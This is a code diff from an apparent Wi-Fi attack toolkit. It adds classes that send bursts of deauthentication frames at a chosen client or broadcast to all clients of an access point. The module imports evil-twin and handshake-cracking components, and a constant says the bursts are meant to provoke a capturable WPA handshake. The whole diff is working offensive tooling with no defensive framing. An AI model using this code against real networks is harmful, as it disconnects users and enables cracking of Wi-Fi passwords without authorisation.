@@ -12,7 +12,9 @@ from __future__ import annotations
 import asyncio
 import logging
 from dataclasses import dataclass
-from typing import Optional
+from typing import Callable, Optional
+
+from rich.markup import escape
 
 from wifit3.campaigns.eviltwin.campaign import csa_target_channel
 from wifit3.crack.handshake import PSK_CAPTURE_AKMS, crackable_captures
@@ -21,6 +23,7 @@ from wifit3.dot11.deauth import build_deauth, deauth_nav_bytes
 from wifit3.dot11.mac import BROADCAST_MAC, str_to_mac
 from wifit3.dot11.pmf import PmfPosture
 from wifit3.models import AccessPoint
+from wifit3.wlan.array import WlanArray
 from wifit3.wlan.interface import WlanInterface
 
 from . import treelog
@@ -28,7 +31,7 @@ from .campaign import Campaign
 
 logger = logging.getLogger(__name__)
 
-BURST_ROUNDS = 10        # deauth_client rounds per client per pass (matches the one-shot X)
+BURST_ROUNDS = 10        # deauth_client rounds per client per burst
 BCAST_COUNT = 20         # broadcast-deauth frames at the end of each round
 SETTLE_SEC = 6.0         # wait after a burst for the provoked handshake to land
 CSA_COUNT = 16           # CSA beacons per burst
@@ -97,6 +100,61 @@ async def deauth_client(iface: WlanInterface, ap_bssid: str, client_bssid: str,
     finally:
         await iface.disable_rx_acks()
     return res
+
+
+class DeauthClientOnce:
+    """One ``deauth_client`` burst on a device leased for the AP's channel; logs the ACK tally."""
+
+    def __init__(self, array: WlanArray, ap: AccessPoint, client_mac: str,
+                 log: Callable[[str], None]) -> None:
+        self.array = array
+        self.ap = ap
+        self.client_mac = client_mac
+        self.log = log
+
+    async def run(self) -> None:
+        self.log(f"De-authenticating [bold]Client {escape(self.client_mac)}[/bold]")
+        try:
+            async with self.array.lease(channel=self.ap.channel) as iface:
+                res = await deauth_client(iface, self.ap.bssid, self.client_mac, rounds=BURST_ROUNDS)
+        except Exception as exc:
+            logger.exception("Deauth %s crashed", self.client_mac)
+            self.log(treelog.leaf_fail(f"Deauth failed: {escape(str(exc))}"))
+            return
+        self.log(treelog.branch(
+            f"sent {res.total_sent} de-auths "
+            f"[dim](AP↔Client ×{res.client_sent})[/dim]"))
+        if not res.measured:  # card lacks TX-ACK detection, nothing to confirm
+            self.log(treelog.leaf("[dim]ACKs unknown (device does not support TX-ACK)[/dim]"))
+            return
+        detail = f"[dim](client {res.client_acks}/{res.client_sent} · AP {res.ap_acks}/{res.ap_sent})[/dim]"
+        if res.total_acked:
+            self.log(treelog.leaf(
+                f"[bold][cyan]{res.total_acked}[/cyan]/{res.total_sent} ACKs[/bold] {detail}"))
+        else:
+            self.log(treelog.leaf(
+                f"[bold][red]0[/red]/{res.total_sent} ACKs[/bold] [dim](unacknowledged)[/dim]"))
+
+
+class DeauthBroadcastOnce:
+    """One ``deauth_broadcast`` burst on a device leased for the AP's channel."""
+
+    def __init__(self, array: WlanArray, ap: AccessPoint, log: Callable[[str], None]) -> None:
+        self.array = array
+        self.ap = ap
+        self.log = log
+
+    async def run(self) -> None:
+        self.log("De-authenticating [bold]all clients[/bold] [dim](Broadcast)[/dim]")
+        try:
+            async with self.array.lease(channel=self.ap.channel) as iface:
+                sent = await deauth_broadcast(iface, self.ap.bssid, count=BCAST_COUNT)
+        except Exception as exc:
+            logger.exception("Broadcast deauth crashed")
+            self.log(treelog.leaf_fail(f"Broadcast failed: {escape(str(exc))}"))
+            return
+        # Broadcast frames are never ACKed: a neutral leaf (no green ✓).
+        self.log(treelog.leaf(f"sent {sent} de-auths [dim](AP→broadcast)[/dim]"))
 
 
 class DeauthCampaign(Campaign):
